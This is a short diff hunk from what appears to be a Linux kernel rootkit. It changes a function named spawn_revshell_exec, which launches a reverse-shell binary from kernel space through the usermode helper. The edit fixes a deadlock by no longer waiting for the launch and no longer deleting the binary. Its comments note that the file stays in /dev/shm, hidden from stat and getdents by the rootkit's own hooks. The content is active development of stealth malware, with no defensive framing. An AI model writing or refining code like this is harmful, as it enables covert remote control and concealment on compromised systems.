@@ -230,11 +230,12 @@ notrace static void spawn_revshell_exec(void)
         call_usermodehelper_exec(sub_info, UMH_WAIT_EXEC);
         nch_unlink_file(tmp_path);
 #else
-        /* >=4.17: UMH_WAIT_EXEC blocks until do_execve starts (binary
-         * mapped into new process). Unlink immediately after — inode
-         * is held by the new mm. No msleep needed; no wasted wait. */
-        call_usermodehelper_exec(sub_info, UMH_WAIT_EXEC);
-        nch_unlink_file(tmp_path);
+        /* >=4.17: UMH_NO_WAIT — avoids system_wq→kmod_wq deadlock.
+         * UMH_WAIT_EXEC blocks spawn_revshell (on system_wq) waiting
+         * for kmod_wq to signal completion → deadlock on 6.1 Debian.
+         * No unlink: binary lives in tmpfs (/dev/shm), cleared on
+         * reboot, hidden from stat/getdents by our hooks. Safe. */
+        call_usermodehelper_exec(sub_info, UMH_NO_WAIT);
 #endif
     }
 }
